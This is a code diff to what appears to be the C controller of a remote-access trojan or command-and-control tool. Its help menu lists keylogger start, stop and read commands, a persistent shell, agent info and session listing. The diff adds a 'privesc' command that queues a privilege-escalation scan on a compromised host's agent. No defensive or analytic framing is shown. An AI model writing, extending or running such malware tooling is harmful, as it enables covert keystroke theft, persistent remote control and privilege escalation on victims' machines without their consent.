@@ -459,6 +459,7 @@ static void print_help(void)
     printf("    keylog_start       Start keylogger\n");
     printf("    keylog_stop        Stop keylogger\n");
     printf("    keylog_read        Read captured keystrokes\n");
+    printf("    privesc            Scan for privilege escalation vectors\n");
     printf("    shell_stop         Stop the persistent shell\n");
     printf("    info               Get system info from agent\n");
     printf("    sessions           List active sessions\n");
@@ -677,6 +678,13 @@ int main(void)
             int seq = s ? session_next_seq(s->id) : 1;
             queue_command(CMD_KEYLOG_READ, "", seq);
             printf("[controller] queued: keylog_read (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "privesc") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_PRIVESC, "", seq);
+            printf("[controller] queued: privesc (seq %d)\n", seq);
             continue;
         }
 
